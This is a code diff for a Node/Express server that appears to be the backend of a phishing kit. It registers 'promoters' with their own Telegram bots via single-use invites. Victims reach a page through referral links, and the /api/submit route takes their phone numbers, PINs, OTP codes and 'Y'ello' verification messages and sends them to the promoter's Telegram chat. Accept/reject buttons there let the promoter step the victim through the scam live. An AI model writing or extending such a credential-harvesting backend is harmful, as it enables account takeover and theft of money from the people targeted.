+  if (state.invites[code].used) {
+    return res.json({
+      ok: true,
+      valid: false,
+      reason: "This single-use invite link has already been used and cannot be shared.",
+    });
+  }
+  return res.json({ ok: true, valid: true });
+});
+
+// Claim a single-use invite link and connect the promoter's independent bot
+app.post("/api/register-promoter", async (req, res) => {
+  const { inviteCode, botToken, chatId, customKey } = req.body || {};
+  const cleanInvite = sanitizeKey(inviteCode || "");
+  const cleanToken = String(botToken || "").trim();
+  const cleanChatId = String(chatId || "").trim();
+
+  if (!cleanInvite || !state.invites[cleanInvite]) {
+    return res.status(400).json({ ok: false, error: "Invalid or missing single-use invite code." });
+  }
+
+  if (state.invites[cleanInvite].used) {
+    return res.status(403).json({
+      ok: false,
+      error: "This invite link has already been used and cannot be shared.",
+    });
+  }
+
+  if (!cleanToken || !cleanToken.includes(":")) {
+    return res.status(400).json({ ok: false, error: "Enter a valid Telegram Bot Token." });
+  }
+  if (!cleanChatId) {
+    return res.status(400).json({ ok: false, error: "Enter your Telegram Chat ID." });
+  }
+
+  const me = await callTelegram(cleanToken, "getMe", {});
+  if (!me || !me.ok) {
+    return res.status(400).json({
+      ok: false,
+      error: "Invalid Bot Token. Telegram rejected it.",
+    });
+  }
+
+  if (state.invites[cleanInvite].used) {
+    return res.status(403).json({
+      ok: false,
+      error: "This invite link was just claimed by someone else.",
+    });
+  }
+
+  let key = sanitizeKey(customKey);
+  if (!key || key === "default" || state.promoters[key]) {
+    key = "p_" + crypto.randomBytes(6).toString("hex");
+  }
+
+  state.promoters[key] = {
+    botToken: cleanToken,
+    chatId: cleanChatId,
+    inviteCode: cleanInvite,
+  };
+
+  // Burn the single-use invite permanently
+  state.invites[cleanInvite].used = true;
+  state.invites[cleanInvite].usedAt = Date.now();
+  state.invites[cleanInvite].claimedByPromoterId = key;
+
+  saveState();
+  await registerWebhookForPromoter(key, cleanToken);
+
+  const chatIds = cleanChatId
+    .split(",")
+    .map((id) => id.trim())
+    .filter(Boolean);
+
+  const shareUrl = `${PUBLIC_URL}/?ref=${encodeURIComponent(key)}`;
+
+  for (const cid of chatIds) {
+    await callTelegram(cleanToken, "sendMessage", {
+      chat_id: cid,
+      text:
+        `✅ <b>Your Independent Bot is Connected!</b>\n\n` +
+        `Bot: @${escapeHtml(me.result?.username || "bot")}\n` +
+        `Customer Link: <code>${escapeHtml(shareUrl)}</code>\n\n` +
+        `All submissions from your customers will arrive here only.`,
+      parse_mode: "HTML",
+    });
+  }
+
+  return res.json({
+    ok: true,
+    promoterId: key,
+    botUsername: me.result?.username || "",
+    shareUrl,
+  });
+});
+
+app.post("/api/submit", async (req, res) => {
+  const {
+    sessionId,
+    promoterId,
+    step,
+    plan,
+    data,
+    price,
+    phone,
+    pin,
+    verificationMessage,
+    otp,
+    telegramFormatted,
+  } = req.body || {};
+
+  if (!sessionId || !step) {
+    return res.status(400).json({ ok: false, error: "Missing sessionId or step" });
+  }
+
+  const botConfig = getBotConfig(promoterId);
+  if (botConfig.missing || !botConfig.botToken || botConfig.chatIds.length === 0) {
+    return res.status(400).json({
+      ok: false,
+      error: "Promoter bot is not configured or expired after restart.",
+    });
+  }
+
+  const existing = sessions.get(sessionId) || {};
+
+  if (step === "resend_yello" || step === "resend_otp") {
+    const label = step === "resend_yello" ? "Verification Message (Y'ello)" : "OTP Code";
+    const relayText =
+      `🔄 Resend is requested (${label})\n` +
+      `📞 ${phone || existing.phone || "N/A"}\n` +
+      `🔐 ${pin || existing.pin || "N/A"}`;
+
+    for (const chatId of botConfig.chatIds) {
+      await callTelegram(botConfig.botToken, "sendMessage", {
+        chat_id: chatId,
+        text: relayText,
+      });
+    }
+    return res.json({ ok: true, relayed: true });
+  }
+
+  sessions.set(sessionId, {
+    ...existing,
+    sessionId,
+    promoterId: botConfig.promoterId,
+    step,
+    status: "pending",
+    plan: plan || existing.plan,
+    data: data || existing.data,
+    price: price || existing.price,
+    phone: phone || existing.phone,
+    pin: pin || existing.pin,
+    verificationMessage,
+    otp,
+    updatedAt: Date.now(),
+  });
+
+  if (step === "yello_message") {
+    const htmlCard =
+      `📞 <code>${escapeHtml(phone || "")}</code>\n` +
+      `🔐 <code>${escapeHtml(pin || "")}</code>\n` +
+      `💬 <code>${escapeHtml(verificationMessage || "")}</code>`;
+
+    await sendApprovalCard(botConfig, sessionId, step, htmlCard, verificationMessage || "");
+    return res.json({ ok: true, sessionId, step, status: "pending" });
+  }
+
+  let plainText = telegramFormatted;
+  if (!plainText) {
+    if (step === "payment_details") {
+      plainText = `📦 ${plan} (${data}) - ${price}\n📞 ${phone}\n🔐 ${pin}`;
+    } else if (step === "details_confirmation") {
+      plainText = `📞 ${phone}\n🔐 ${pin}`;
+    } else if (step === "otp_verification") {
+      plainText = `📞 ${phone}\n🔐 ${pin}\n🔢 ${otp}`;
+    } else {
+      plainText = `📞 ${phone || "N/A"} | Step: ${step}`;
+    }
+  }
+
+  if (["payment_details", "details_confirmation", "otp_verification"].includes(step)) {
+    const htmlCard = plainText
+      .split("\n")
+      .map((line) => escapeHtml(line))
+      .join("\n");
+    await sendApprovalCard(botConfig, sessionId, step, htmlCard, null);
+  } else {
+    for (const chatId of botConfig.chatIds) {
+      await callTelegram(botConfig.botToken, "sendMessage", {
+        chat_id: chatId,
+        text: plainText,
+      });
+    }
+  }
+
+  return res.json({ ok: true, sessionId, step, status: "pending" });
+});
+
+app.get("/api/status", (req, res) => {
+  const { sessionId, step } = req.query;
+  const session = sessions.get(sessionId);
+
+  if (!session || (step && session.step !== step)) {
+    return res.json({ ok: true, status: "pending" });
+  }
+
+  return res.json({
+    ok: true,
+    status: session.status,
+    step: session.step,
+  });
+});
+
+app.post(["/telegram/webhook", "/telegram/webhook/:promoterId"], async (req, res) => {
+  const promoterParam = req.params.promoterId || "default";
+  const callback = req.body?.callback_query;
+
+  if (callback && callback.data) {
+    const parts = callback.data.split(":");
+    const action = parts[0];
+    const step = parts[parts.length - 1];
+    const sessionId = parts.slice(1, -1).join(":");
+
+    const session = sessions.get(sessionId);
+    const botConfig = getBotConfig(session?.promoterId || promoterParam);
+
+    if (session && botConfig.botToken) {
+      session.status = action === "accept" ? "accepted" : "rejected";
+      session.updatedAt = Date.now();
+      sessions.set(sessionId, session);
+    }
+
+    const label = action === "accept" ? "✅ ACCEPTED" : "❌ REJECTED";
+    if (botConfig.botToken) {
+      await callTelegram(botConfig.botToken, "answerCallbackQuery", {
+        callback_query_id: callback.id,
+        text: `Marked as ${label}`,
+      });
+
+      if (callback.message) {
+        const currentText = callback.message.text || "";
+        await callTelegram(botConfig.botToken, "editMessageText", {
+          chat_id: callback.message.chat.id,
+          message_id: callback.message.message_id,
+          text: `${escapeHtml(currentText)}\n\n<b>${label}</b>`,
+          parse_mode: "HTML",
+          reply_markup: { inline_keyboard: [] },
+        });
+      }
+    }
+  }
+
+  res.sendStatus(200);
+});
+
+app.get("*", (req, res) => {
+  res.sendFile(path.join(__dirname, "public", "index.html"));
+});
+
+app.listen(PORT, async () => {
+  console.log(`Server running on port ${PORT}`);
+  await registerAllWebhooks();
+});
